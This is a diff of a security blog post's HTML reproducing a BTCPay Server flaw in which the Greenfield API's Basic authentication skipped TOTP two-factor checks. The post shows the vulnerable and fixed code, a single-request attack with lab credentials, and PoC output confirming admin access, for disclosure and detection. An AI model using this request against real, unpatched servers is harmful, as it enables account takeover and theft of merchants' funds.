@@ -1,25 +1,19 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width">
-<meta name="theme-color" content="#222" media="(prefers-color-scheme: light)">
-<meta name="theme-color" content="#222" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 8.1.1">
-
-  <link rel="apple-touch-icon" sizes="180x180" href="/images/apple-touch-icon.png">
-  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon-192x192.png">
-  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.ico">
-  <link rel="mask-icon" href="/images/logo.svg" color="#222">
-
-<link rel="stylesheet" href="/css/main.css">
-
-
-
-<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.3.1/css/all.min.css" integrity="sha256-4Lad8m4ZWW1Lgb9+sMVLYEfnIh7BjV1NQMEe79Pviks=" crossorigin="anonymous">
-
-<script class="next-config" data-name="main" type="application/json">{"hostname":"blog.al4n4n.com","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.1","exturl":false,"sidebar":{"position":"left","width_expanded":320,"width_dual_column":240,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"default","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"mac"},"fold":{"enable":false,"height":500},"language":false},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"pangu":false,"comments":{"style":"tabs","active":null,"storage":true,"lazyload":false,"nav":null},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"Searching...","empty":"We didn't find any results for the search: ${query}","hits_time":"${hits} results found in ${time} ms","hits":"${hits} results found"},"path":"/search.json","localsearch":{"enable":true,"top_n_per_article":1,"unescape":false,"preload":false}}</script><script src="/js/config.js" defer></script>
-
-    <meta name="description" content="BTCPay Server&#39;s Greenfield API bypasses TOTP 2FA because the Basic Auth handler only checks for FIDO2 hardware keys, not authenticator apps. Email + password &#x3D; full API access. Fixed in v2.4.2 (PR #74">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>BTCPay Server: The 2FA That Only Protected the Front Door | Al4n4n&#39;s Blog</title>
+<script>
+{
+  // Set the theme before the page shows: the choice of the reader, or the setting of the system.
+  let choice;
+  try { choice = localStorage.getItem('theme'); } catch {}
+  document.documentElement.dataset.theme = choice || (matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light');
+}
+</script>
+<link rel="canonical" href="https://blog.al4n4n.com/btcpay-greenfield-2fa-bypass/">
+<meta name="description" content="BTCPay Server&#39;s Greenfield API bypasses TOTP 2FA because the Basic Auth handler only checks for FIDO2 hardware keys, not authenticator apps. Email + password &#x3D; full API access. Fixed in v2.4.2 (PR #74">
 <meta property="og:type" content="article">
 <meta property="og:title" content="BTCPay Server: The 2FA That Only Protected the Front Door">
 <meta property="og:url" content="https://blog.al4n4n.com/btcpay-greenfield-2fa-bypass/">
@@ -42,243 +36,43 @@
 <meta property="article:tag" content="Vulnerability Analysis">
 <meta name="twitter:card" content="summary_large_image">
 <meta name="twitter:image" content="https://blog.al4n4n.com/btcpay-greenfield-2fa-bypass/poster.png">
-
-
-<link rel="canonical" href="https://blog.al4n4n.com/btcpay-greenfield-2fa-bypass/">
-
-
-<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"en","comments":true,"permalink":"https://blog.al4n4n.com/btcpay-greenfield-2fa-bypass/","path":"btcpay-greenfield-2fa-bypass/","title":"BTCPay Server: The 2FA That Only Protected the Front Door"}</script>
-
-<script class="next-config" data-name="calendar" type="application/json">""</script>
-<title>BTCPay Server: The 2FA That Only Protected the Front Door | Al4n4n's Blog</title>
-  
-
-
-
-  <script defer src='https://static.cloudflareinsights.com/beacon.min.js' data-cf-beacon='{&quot;token&quot;: &quot;4c280a5d2f064d3290f81891059072fc&quot;}'></script>
-
-
-
-
-
-  
-<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
-
-  <script src="https://cdnjs.cloudflare.com/ajax/libs/hexo-generator-searchdb/1.5.0/search.js" integrity="sha256-xFC6PJ82SL9b3WkGjFavNiA9gm5z6UBxWPiu4CYjptg=" crossorigin="anonymous" defer></script>
-<script src="/js/third-party/search/local-search.js" defer></script>
-
-
-  <script class="next-config" data-name="mermaid" type="application/json">{"enable":true,"theme":{"light":"default","dark":"dark"},"js":{"url":"https://cdnjs.cloudflare.com/ajax/libs/mermaid/11.10.1/mermaid.min.js","integrity":"sha256-BmQmdWDS8X2OTbrwELWK366LV6escyWhHHe0XCTU/Hk="}}</script>
-  <script src="/js/third-party/tags/mermaid.js" defer></script>
-
-
-
-
-
-  
-
-
-
-
+<link rel="icon" href="/images/favicon.ico" sizes="any">
+<link rel="icon" type="image/png" sizes="192x192" href="/images/favicon-192x192.png">
+<link rel="apple-touch-icon" href="/images/apple-touch-icon.png">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Source+Serif+4:ital,opsz,wght@0,8..60,400;0,8..60,600;1,8..60,400&amp;family=Source+Code+Pro:wght@400;600&amp;display=swap">
+<link rel="stylesheet" href="/css/style.css">
+<script src="/js/site.js" defer></script>
 <script type="application/ld+json">{"@context":"https://schema.org","@type":"TechArticle","headline":"BTCPay Server: The 2FA That Only Protected the Front Door","description":"BTCPay Server's Greenfield API bypasses TOTP 2FA because the Basic Auth handler only checks for FIDO2 hardware keys, not authenticator apps. Email + password = full API access. Fixed in v2.4.2 (PR #7491). Lab reproduction, detection rules, PCAP.","url":"https://blog.al4n4n.com/btcpay-greenfield-2fa-bypass/","mainEntityOfPage":"https://blog.al4n4n.com/btcpay-greenfield-2fa-bypass/","datePublished":"2026-11-04T19:00:00.000Z","dateModified":"2026-11-04T19:00:00.000Z","author":{"@type":"Person","name":"Al4n \"Dadb0d\" 4n","url":"https://blog.al4n4n.com/about/"},"image":"https://blog.al4n4n.com/btcpay-greenfield-2fa-bypass/poster.png","keywords":"Vulnerability Analysis, Proof of Concept, BTCPay Server, Authentication Bypass, CWE-287, Two-Factor Authentication, Bitcoin, Lightning Network, API Security, Detection Rules","inLanguage":"en"}</script>
-  <noscript>
-    <link rel="stylesheet" href="/css/noscript.css">
-  </noscript>
-<link rel="alternate" href="/atom.xml" title="Al4n4n's Blog" type="application/atom+xml">
+<script defer src="https://static.cloudflareinsights.com/beacon.min.js" data-cf-beacon='{"token": "4c280a5d2f064d3290f81891059072fc"}'></script>
+
+<meta name="generator" content="Hexo 8.1.1"><link rel="alternate" href="/atom.xml" title="Al4n4n's Blog" type="application/atom+xml">
 </head>
-
-<body itemscope itemtype="http://schema.org/WebPage">
-  <div class="headband"></div>
-
-  <main class="main">
-    <div class="column">
-      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
-  <div class="site-nav-search popup-trigger" aria-label="Search" role="button">
-      <i class="fa fa-search fa-fw fa-lg"></i>
+<body>
+<header class="side">
+<div class="stay">
+  <a class="name" href="/"><img src="/images/logo.png" alt="" width="56" height="56">Al4n4n</a>
+  <p class="intro">I reproduce public security bugs, explain why they happen, and share a PoC that runs.</p>
+  <div class="tools">
+    <button type="button" data-open="search" aria-label="Search"><svg viewBox="0 0 24 24" aria-hidden="true"><circle cx="10.5" cy="10.5" r="6.5"/><path d="m15.500 15.500 5 5"/></svg><span>Search</span><kbd>/</kbd></button>
+    <button type="button" class="theme" aria-label="Change between light and dark" title="Change between light and dark"><svg viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8.500"/><path d="M12 3.500a8.500 8.500 0 0 1 0 17z" fill="currentColor"/></svg></button>
   </div>
-
-  <div class="site-meta">
-
-    <a href="/" class="brand" rel="start">
-      <i class="logo-line"></i>
-      <p class="site-title">Al4n4n's Blog</p>
-      <i class="logo-line"></i>
-    </a>
-      <p class="site-subtitle" itemprop="description">Build something meaningful</p>
-  </div>
-
-  <div class="site-nav-toggle" aria-label="Toggle navigation bar" role="button">
-      <i class="fa fa-ellipsis fa-fw fa-lg"></i>
-  </div>
-</div>
-
-
-
-<nav class="site-nav">
-  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section"><i class="fa fa-home fa-fw"></i>Home</a></li><li class="menu-item menu-item-topics"><a href="/categories/" rel="section"><i class="fa fa-layer-group fa-fw"></i>Topics</a></li><li class="menu-item menu-item-about"><a href="/about/" rel="section"><i class="fa fa-user fa-fw"></i>About</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section"><i class="fa fa-archive fa-fw"></i>Archives</a></li>
-      <li class="menu-item menu-item-search">
-        <a role="button" class="popup-trigger"><i class="fa fa-search fa-fw"></i>Search
-        </a>
-      </li>
-  </ul>
-</nav>
-
-
-
-  
-  <template id="search-popup-template"><div class="search-pop-overlay">
-    <div class="popup search-popup">
-      <div class="search-header">
-        <span class="search-icon">
-          <i class="fa fa-search"></i>
-        </span>
-        <div class="search-input-container">
-          <input autocomplete="off" autocapitalize="off" maxlength="80"
-                placeholder="Searching..." spellcheck="false"
-                type="search" class="search-input">
-        </div>
-        <span class="popup-btn-close" role="button">
-          <i class="fa fa-times-circle"></i>
-        </span>
-      </div>
-      <div class="search-result-container">
-        <div class="search-result-icon">
-          <i class="fa fa-spinner fa-pulse fa-5x"></i>
-        </div>
-      </div>
-    </div>
-  </div></template>
-
-</header>
-        
-  
-  <aside class="sidebar">
-
-    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
-      <ul class="sidebar-nav">
-        <li class="sidebar-nav-toc">
-          Table of Contents
-        </li>
-        <li class="sidebar-nav-overview">
-          Overview
-        </li>
-      </ul>
-
-      <div class="sidebar-panel-container">
-        <!--noindex-->
-        <div class="post-toc-wrap sidebar-panel">
-            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#what-the-greenfield-api-controls"><span class="nav-text">What the Greenfield API controls</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#the-vulnerable-code"><span class="nav-text">The vulnerable code</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#the-attack-chain"><span class="nav-text">The attack chain</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#the-proof"><span class="nav-text">The proof</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#negative-control"><span class="nav-text">Negative control</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#honest-impact-assessment"><span class="nav-text">Honest impact assessment</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#detection"><span class="nav-text">Detection</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#the-fix"><span class="nav-text">The fix</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#timeline"><span class="nav-text">Timeline</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#reproduction"><span class="nav-text">Reproduction</span></a></li></ol></div>
-        </div>
-        <!--/noindex-->
-
-        <div class="site-overview-wrap sidebar-panel">
-          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
-    <img class="site-author-image" itemprop="image" alt="Al4n "Dadb0d" 4n"
-      src="/images/logo.png">
-  <p class="site-author-name" itemprop="name">Al4n "Dadb0d" 4n</p>
-  <div class="site-description" itemprop="description">Passionate security researcher; AI enthusiast; with a dadbod</div>
-</div>
-<div class="site-state-wrap animated">
-  <nav class="site-state">
-      <div class="site-state-item site-state-posts">
-        <a href="/archives/">
-          <span class="site-state-item-count">36</span>
-          <span class="site-state-item-name">posts</span>
-        </a>
-      </div>
-      <div class="site-state-item site-state-categories">
-          <a href="/categories/">
-        <span class="site-state-item-count">6</span>
-        <span class="site-state-item-name">topics</span></a>
-      </div>
-      <div class="site-state-item site-state-tags">
-        <span class="site-state-item-count">179</span>
-        <span class="site-state-item-name">tags</span>
-      </div>
+  <nav aria-label="Main">
+    <a href="/"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M5 6h14M5 12h14M5 18h9"/></svg>Posts</a>
+    <a href="/categories/"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M4 12.500V4h8.500l7.500 7.500-8.500 8.500z"/><circle cx="8.300" cy="8.300" r=".8" fill="currentColor"/></svg>Topics</a>
+    <a href="/about/"><svg viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="8.200" r="3.700"/><path d="M4.800 20a7.200 7.200 0 0 1 14.400 0"/></svg>About</a>
+    <a target="_blank" rel="noopener" href="https://github.com/al4n4n/achilles-heel"><svg viewBox="0 0 24 24" aria-hidden="true" class="solid"><path d="M12 1.800a10.400 10.400 0 0 0-3.300 20.300c.5.1.7-.2.7-.5v-1.800c-2.900.6-3.500-1.400-3.500-1.400-.5-1.200-1.200-1.500-1.200-1.500-.9-.6.1-.6.1-.6 1 .1 1.600 1.100 1.600 1.100.9 1.600 2.400 1.100 3 .9.1-.7.4-1.100.7-1.400-2.300-.3-4.800-1.200-4.800-5.200 0-1.100.4-2.100 1.100-2.800-.1-.3-.5-1.300.1-2.800 0 0 .9-.3 2.900 1.100a10 10 0 0 1 5.200 0c2-1.400 2.900-1.100 2.900-1.100.6 1.500.2 2.500.1 2.800.7.7 1.100 1.700 1.100 2.800 0 4-2.500 4.900-4.800 5.200.4.3.7 1 .7 1.900v2.800c0 .3.2.6.7.5A10.400 10.400 0 0 0 12 1.800Z"/></svg>GitHub</a>
+    <a href="/atom.xml"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M5 11a8 8 0 0 1 8 8M5 4.500A14.500 14.500 0 0 1 19.500 19"/><circle cx="6.200" cy="17.800" r="1" fill="currentColor"/></svg>RSS</a>
   </nav>
+  <nav class="contents" aria-label="On this page"><p>On this page</p><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#what-the-greenfield-api-controls"><span class="toc-text">What the Greenfield API controls</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#the-vulnerable-code"><span class="toc-text">The vulnerable code</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#the-attack-chain"><span class="toc-text">The attack chain</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#the-proof"><span class="toc-text">The proof</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#negative-control"><span class="toc-text">Negative control</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#honest-impact-assessment"><span class="toc-text">Honest impact assessment</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#detection"><span class="toc-text">Detection</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#the-fix"><span class="toc-text">The fix</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#timeline"><span class="toc-text">Timeline</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#reproduction"><span class="toc-text">Reproduction</span></a></li></ol></nav>
 </div>
-  <div class="links-of-author animated">
-      <span class="links-of-author-item">
-        <a href="https://github.com/al4n4n" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;al4n4n" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
-      </span>
-      <span class="links-of-author-item">
-        <a href="/atom.xml" title="RSS → &#x2F;atom.xml" rel="noopener me"><i class="fa fa-rss fa-fw"></i>RSS</a>
-      </span>
-  </div>
+</header>
 
-        </div>
-      </div>
-    </div>
-
-    
-  </aside>
-
-
-    </div>
-
-    <div class="main-inner post posts-expand">
-
-
-  
-
-
-<div class="post-block">
-  
-  
-
-  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="en">
-    <link itemprop="mainEntityOfPage" href="https://blog.al4n4n.com/btcpay-greenfield-2fa-bypass/">
-
-    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
-      <meta itemprop="image" content="/images/logo.png">
-      <meta itemprop="name" content="Al4n "Dadb0d" 4n">
-    </span>
-
-    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
-      <meta itemprop="name" content="Al4n4n's Blog">
-      <meta itemprop="description" content="Passionate security researcher; AI enthusiast; with a dadbod">
-    </span>
-
-    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
-      <meta itemprop="name" content="BTCPay Server: The 2FA That Only Protected the Front Door | Al4n4n's Blog">
-      <meta itemprop="description" content="BTCPay Server&#39;s Greenfield API bypasses TOTP 2FA because the Basic Auth handler only checks for FIDO2 hardware keys, not authenticator apps. Email + password &#x3D; full API access. Fixed in v2.4.2 (PR #7491). Lab reproduction, detection rules, PCAP.">
-    </span>
-      <header class="post-header">
-        <h1 class="post-title" itemprop="name headline">
-          BTCPay Server: The 2FA That Only Protected the Front Door
-        </h1>
-
-        <div class="post-meta-container">
-          <div class="post-meta">
-    <span class="post-meta-item">
-      <span class="post-meta-item-icon">
-        <i class="far fa-calendar"></i>
-      </span>
-      <span class="post-meta-item-text">Posted on</span>
-
-      <time title="Created: 2026-11-04 11:00:00" itemprop="dateCreated datePublished" datetime="2026-11-04T11:00:00-08:00">2026-11-04</time>
-    </span>
-    <span class="post-meta-item">
-      <span class="post-meta-item-icon">
-        <i class="far fa-folder"></i>
-      </span>
-      <span class="post-meta-item-text">In</span>
-        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
-          <a href="/categories/Web-Apps/" itemprop="url" rel="index"><span itemprop="name">Web Apps</span></a>
-        </span>
-    </span>
-
-  
-</div>
-
-            <div class="post-description">BTCPay Server's Greenfield API bypasses TOTP 2FA because the Basic Auth handler only checks for FIDO2 hardware keys, not authenticator apps. Email + password = full API access. Fixed in v2.4.2 (PR #7491). Lab reproduction, detection rules, PCAP.</div>
-        </div>
-      </header>
-
-    
-    
-    
-    <div class="post-body" itemprop="articleBody"><p>BTCPay Server is the self-hosted payment processor that Bitcoin merchants use to avoid custodial middlemen. It runs their Lightning nodes, holds their wallet keys, and processes their transactions. Over 30,000 instances run in the wild — on Umbrel boxes, Start9 nodes, bare Docker hosts, and enterprise setups. When BTCPay tells its users to enable two-factor authentication, they trust that the second factor actually matters.</p>
+<main>
+<article class="text">
+<h1>BTCPay Server: The 2FA That Only Protected the Front Door</h1>
+<p class="info"><time datetime="2026-11-04T19:00:00.000Z">November 4, 2026</time><a href="/categories/Web-Apps/">Web Apps</a></p>
+<p>BTCPay Server is the self-hosted payment processor that Bitcoin merchants use to avoid custodial middlemen. It runs their Lightning nodes, holds their wallet keys, and processes their transactions. Over 30,000 instances run in the wild — on Umbrel boxes, Start9 nodes, bare Docker hosts, and enterprise setups. When BTCPay tells its users to enable two-factor authentication, they trust that the second factor actually matters.</p>
 <p>On builds up to 2.4.1, it didn’t. Not on the API.</p>
 <p>The Greenfield API — BTCPay’s RESTful interface for everything from store management to Lightning node control — accepts HTTP Basic authentication. The handler that processes <code>Authorization: Basic</code> headers has a single multi-factor gate, and that gate checks for exactly one type of 2FA: FIDO2 hardware keys. If your second factor is a TOTP authenticator app (as it is for the vast majority of users), the handler sees zero FIDO2 credentials, shrugs, and authenticates you with just your password. The browser login page enforces TOTP correctly. The API does not. Two doors to the same house, one locked, one wide open.</p>
 <p>This was fixed in v2.4.2 (<a target="_blank" rel="noopener" href="https://github.com/btcpayserver/btcpayserver/pull/7491">PR #7491</a>) after being reported by @benthecarman. Attackers exploited it in the wild — Lightning nodes were drained after credentials were stolen. I reproduced it in a local lab to understand what the bypass actually gives an attacker and to ship detection rules.</p>
@@ -288,39 +82,78 @@
 <h2 id="what-the-greenfield-api-controls"><a href="#what-the-greenfield-api-controls" class="headerlink" title="What the Greenfield API controls"></a>What the Greenfield API controls</h2><p>The Greenfield API is BTCPay Server’s programmatic interface. It manages stores, invoices, wallets, payouts, pull payments, users, server settings, and — critically — Lightning nodes. If you can authenticate to it, you can do everything the web UI does and more. Server-admin accounts get the <code>Unrestricted</code> permission: every endpoint, every store, every node.</p>
 <p>The API supports multiple authentication methods: API keys (scoped), Bearer tokens, and HTTP Basic authentication (email + password). Basic auth is the simplest — a single header with base64-encoded credentials — and it’s the one the bypass affects.</p>
 <h2 id="the-vulnerable-code"><a href="#the-vulnerable-code" class="headerlink" title="The vulnerable code"></a>The vulnerable code</h2><p>The authentication decision lives in one file: <code>BasicAuthenticationHandler.cs</code>. Here’s the relevant section from v2.4.1:</p>
-<figure class="highlight csharp"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// BTCPayServer/Security/GreenField/BasicAuthenticationHandler.cs (v2.4.1)</span></span><br><span class="line"><span class="keyword">if</span> (user.Fido2Credentials.Any())                    <span class="comment">// &lt;-- THE BUG</span></span><br><span class="line">&#123;</span><br><span class="line">    <span class="keyword">return</span> Fail(<span class="string">&quot;Cannot use Basic authentication &quot;</span></span><br><span class="line">                <span class="string">&quot;when multi-factor is enabled.&quot;</span>);</span><br><span class="line">&#125;</span><br><span class="line"><span class="keyword">var</span> result = <span class="keyword">await</span> signInManager</span><br><span class="line">    .CheckPasswordSignInAsync(user, password, <span class="literal">true</span>);</span><br><span class="line"><span class="comment">// ... issues ClaimsIdentity with Policies.Unrestricted</span></span><br></pre></td></tr></table></figure>
+<pre><code class="highlight csharp"><span class="comment">// BTCPayServer/Security/GreenField/BasicAuthenticationHandler.cs (v2.4.1)</span>
+<span class="keyword">if</span> (user.Fido2Credentials.Any())                    <span class="comment">// &lt;-- THE BUG</span>
+&#123;
+    <span class="keyword">return</span> Fail(<span class="string">&quot;Cannot use Basic authentication &quot;</span>
+                <span class="string">&quot;when multi-factor is enabled.&quot;</span>);
+&#125;
+<span class="keyword">var</span> result = <span class="keyword">await</span> signInManager
+    .CheckPasswordSignInAsync(user, password, <span class="literal">true</span>);
+<span class="comment">// ... issues ClaimsIdentity with Policies.Unrestricted</span></code></pre>
 
 <p><code>user.Fido2Credentials.Any()</code> returns true only for users who registered a hardware security key. A TOTP-only user has zero FIDO2 credentials. The check evaluates to false, the password is verified, and the handler issues a claims identity carrying <code>Unrestricted</code> plus the user’s roles. Two-factor authentication is never consulted.</p>
 <p>The browser login path is a completely separate code path. It goes through ASP.NET Identity’s <code>PasswordSignInAsync</code>, which calls <code>IsTwoFactorEnabledAsync</code> and redirects to <code>/login/second-login</code> for the TOTP prompt. The API handler reimplements its own MFA check — and gets it wrong.</p>
 <p>The fix in PR #7491 replaces the FIDO2-only test:</p>
-<figure class="highlight csharp"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// v2.4.2</span></span><br><span class="line"><span class="keyword">if</span> (<span class="keyword">await</span> signInManager.IsTwoFactorEnabledAsync(user))  <span class="comment">// &lt;-- THE FIX</span></span><br><span class="line">&#123;</span><br><span class="line">    <span class="keyword">return</span> Fail(<span class="string">&quot;Cannot use Basic authentication &quot;</span></span><br><span class="line">                <span class="string">&quot;when multi-factor is enabled.&quot;</span>);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<pre><code class="highlight csharp"><span class="comment">// v2.4.2</span>
+<span class="keyword">if</span> (<span class="keyword">await</span> signInManager.IsTwoFactorEnabledAsync(user))  <span class="comment">// &lt;-- THE FIX</span>
+&#123;
+    <span class="keyword">return</span> Fail(<span class="string">&quot;Cannot use Basic authentication &quot;</span>
+                <span class="string">&quot;when multi-factor is enabled.&quot;</span>);
+&#125;</code></pre>
 
 <p><code>IsTwoFactorEnabledAsync</code> checks whether the user has <em>any</em> second factor enabled — TOTP, FIDO2, or future methods. One line, one method call, and the gap is closed.</p>
 <p>v2.4.2 also includes PR #7492: Basic auth for the Greenfield API is now disabled by default and only honored for the first 5 minutes after account creation unless a per-user opt-in is set. Defense in depth.</p>
 <h2 id="the-attack-chain"><a href="#the-attack-chain" class="headerlink" title="The attack chain"></a>The attack chain</h2><p>The attack requires a stolen email and password. No TOTP code, no recovery code, no FIDO2 assertion, no API key. Rate limiting is in place, so online brute force is harder — but phished, leaked, or reused credentials are fair game.</p>
 <p><strong>Step 1:</strong> Send a Basic auth request to any Greenfield endpoint.</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">GET /api/v1/users/me HTTP/1.1</span><br><span class="line">Host: target:8080</span><br><span class="line">Authorization: Basic YWRtaW5AbGFiLmxvY2FsOkxhYi1QYXNzdzByZCEyMDI2</span><br></pre></td></tr></table></figure>
+<pre><code class="highlight plaintext">GET /api/v1/users/me HTTP/1.1
+Host: target:8080
+Authorization: Basic YWRtaW5AbGFiLmxvY2FsOkxhYi1QYXNzdzByZCEyMDI2</code></pre>
 
 <p>The base64 decodes to <code>admin@lab.local:Lab-Passw0rd!2026</code>. No TOTP code anywhere in the request.</p>
 <p><strong>Step 2:</strong> On BTCPay &lt;&#x3D; 2.4.1, the server responds with HTTP 200 and the full user identity:</p>
-<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span><span class="attr">&quot;id&quot;</span><span class="punctuation">:</span><span class="string">&quot;2c043391-...&quot;</span><span class="punctuation">,</span><span class="attr">&quot;email&quot;</span><span class="punctuation">:</span><span class="string">&quot;admin@lab.local&quot;</span><span class="punctuation">,</span><span class="attr">&quot;roles&quot;</span><span class="punctuation">:</span><span class="punctuation">[</span><span class="string">&quot;ServerAdmin&quot;</span><span class="punctuation">]</span><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
+<pre><code class="highlight json"><span class="punctuation">&#123;</span><span class="attr">&quot;id&quot;</span><span class="punctuation">:</span><span class="string">&quot;2c043391-...&quot;</span><span class="punctuation">,</span><span class="attr">&quot;email&quot;</span><span class="punctuation">:</span><span class="string">&quot;admin@lab.local&quot;</span><span class="punctuation">,</span><span class="attr">&quot;roles&quot;</span><span class="punctuation">:</span><span class="punctuation">[</span><span class="string">&quot;ServerAdmin&quot;</span><span class="punctuation">]</span><span class="punctuation">&#125;</span></code></pre>
 
 <p>That’s it. Two steps. One HTTP request. The attacker is now authenticated as a server admin with unrestricted API access.</p>
 <h2 id="the-proof"><a href="#the-proof" class="headerlink" title="The proof"></a>The proof</h2><p>I set up a lab with PostgreSQL, BTCPay 2.4.1 (vulnerable), and BTCPay 2.4.2 (fixed). On each I provisioned an admin account with real TOTP 2FA enabled through the actual web enrollment flow — not a mock, not a database hack, but the same process a real user follows. The database confirmed <code>TwoFactorEnabled=true</code>, an <code>AuthenticatorKey</code> token stored, and zero FIDO2 credentials. The exact vulnerable precondition.</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line">$ python3 poc.py --url http://127.0.0.1:18080 --user admin@lab.local \</span><br><span class="line">    --password &#x27;Lab-Passw0rd!2026&#x27;</span><br><span class="line"></span><br><span class="line">[&lt;] Response: HTTP 200</span><br><span class="line">    &#123;&quot;id&quot;:&quot;2c043391-...&quot;,&quot;email&quot;:&quot;admin@lab.local&quot;,...,&quot;roles&quot;:[&quot;ServerAdmin&quot;],...&#125;</span><br><span class="line"></span><br><span class="line">[+] 2FA BYPASS CONFIRMED</span><br><span class="line">    authenticated as : admin@lab.local</span><br><span class="line">    roles            : [&#x27;ServerAdmin&#x27;]</span><br><span class="line"></span><br><span class="line">[&gt;] Measuring what the bypass unlocks (read-only probes):</span><br><span class="line">    [+] /api/v1/users                         HTTP 200  (reachable)</span><br><span class="line">    [+] /api/v1/stores                        HTTP 200  (reachable)</span><br><span class="line">    [+] /api/v1/server/lightning/BTC/info      HTTP 404  (reachable)</span><br></pre></td></tr></table></figure>
+<pre><code class="highlight plaintext">$ python3 poc.py --url http://127.0.0.1:18080 --user admin@lab.local \
+    --password &#x27;Lab-Passw0rd!2026&#x27;
+
+[&lt;] Response: HTTP 200
+    &#123;&quot;id&quot;:&quot;2c043391-...&quot;,&quot;email&quot;:&quot;admin@lab.local&quot;,...,&quot;roles&quot;:[&quot;ServerAdmin&quot;],...&#125;
+
+[+] 2FA BYPASS CONFIRMED
+    authenticated as : admin@lab.local
+    roles            : [&#x27;ServerAdmin&#x27;]
+
+[&gt;] Measuring what the bypass unlocks (read-only probes):
+    [+] /api/v1/users                         HTTP 200  (reachable)
+    [+] /api/v1/stores                        HTTP 200  (reachable)
+    [+] /api/v1/server/lightning/BTC/info      HTTP 404  (reachable)</code></pre>
 
 <p>The <code>/api/v1/users</code> endpoint lists every account on the server — a server-admin-only endpoint. It returns HTTP 200. The Lightning endpoint returns 404 because I didn’t configure a node in the minimal lab, but the response is 404 (<code>lightning-not-configured</code>), not 401 or 403 — authentication passed; the failure is at the resource level. The endpoint is reachable past the auth gate.</p>
 <p>The verify dashboard ran 5 rounds at 100%:</p>
